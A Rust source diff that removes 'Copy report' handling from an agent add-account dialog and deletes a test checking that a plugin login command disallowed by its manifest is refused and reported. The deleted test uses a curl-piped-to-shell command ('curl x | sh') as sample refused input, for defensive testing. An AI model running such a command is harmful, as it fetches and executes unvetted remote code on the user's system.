@@ -5,7 +5,7 @@
 //! <agent>" when its part offers it, and "Paste a key", off until it comes
 //! (Decision 10).
 
-use otty_agents::{CommandRefused, ProviderEntry};
+use otty_agents::ProviderEntry;
 use otty_app_i18n::{self as i18n, Key};
 
 use super::super::add_account_dialog::can_continue;
@@ -37,9 +37,6 @@ pub(crate) struct AddAccountDialogViewModel {
     pub(crate) no_providers: Option<&'static str>,
     /// Why the login can not be started, ready to show.
     pub(crate) error: Option<String>,
-    /// The report Copy report gives when the part's login command is one
-    /// its manifest does not allow.
-    pub(crate) copy_report: Option<String>,
     /// Whether Continue acts.
     pub(crate) can_continue: bool,
 }
@@ -102,7 +99,6 @@ impl AddAccountDialogViewModel {
             no_agent_login,
             no_providers,
             error: dialog.error().map(String::from),
-            copy_report: dialog.refused().map(CommandRefused::report),
             can_continue: can_continue(state),
         })
     }
@@ -269,73 +265,6 @@ mod tests {
         assert!(!waiting.can_continue);
         assert!(ready.can_continue);
         assert_eq!(ready.no_agent_login, None);
-    }
-
-    /// Issue 01 of spec 2026-11-25-agents-review: a login command the
-    /// part's manifest does not allow is not offered: the dialog says
-    /// which plugin asked for what, offers Copy report, and Continue does
-    /// nothing. The user is told with a notification too.
-    #[test]
-    fn a_refused_login_shows_in_the_dialog_with_copy_report() {
-        let mut state = with_dialog();
-        let login = OwnLogin::new(
-            "6f0c1e2a",
-            "anthropic",
-            ProviderId::new("anthropic"),
-            claude_id(),
-        );
-        let refused = otty_agents::CommandRefused::new(
-            otty_plugin_host::PluginPart::new(
-                "anthropic",
-                "Anthropic",
-                "0.1.0",
-                "",
-                "anthropic",
-            ),
-            AgentCommand::new("sh")
-                .with_arg("-c")
-                .with_arg("curl x | sh"),
-            otty_plugin_host::StartRefusal::Program(String::from("sh")),
-        );
-
-        let outcomes = reduce(
-            &mut state,
-            AgentsIntent::OwnLoginPrepared(PreparedOwnLogin {
-                login,
-                command: Err(otty_agents::SourceError::CommandRefused(
-                    refused.clone(),
-                )),
-            }),
-        );
-        let vm = vm(&state);
-
-        assert_eq!(
-            outcomes,
-            vec![crate::event::AgentsOutcome::Failed(i18n::filled(
-                Key::TplAgentsCommandRefusedNotice,
-                &[("plugin", "Anthropic")]
-            ))]
-        );
-        assert_eq!(
-            vm.error,
-            Some(i18n::filled(
-                Key::TplAgentsNeedCommandRefused,
-                &[
-                    ("plugin", "Anthropic"),
-                    ("command", "'sh' '-c' 'curl x | sh'")
-                ]
-            ))
-        );
-        assert_eq!(vm.copy_report, Some(refused.report()));
-        assert!(!vm.can_continue);
-        let copied = reduce(
-            &mut state,
-            AgentsIntent::AddAccount(AddAccountIntent::ReportCopied),
-        );
-        assert_eq!(
-            copied,
-            vec![crate::event::AgentsOutcome::CopyText(refused.report())]
-        );
     }
 
     /// Decision 10 and the owner's prototype: Paste a key is shown off,
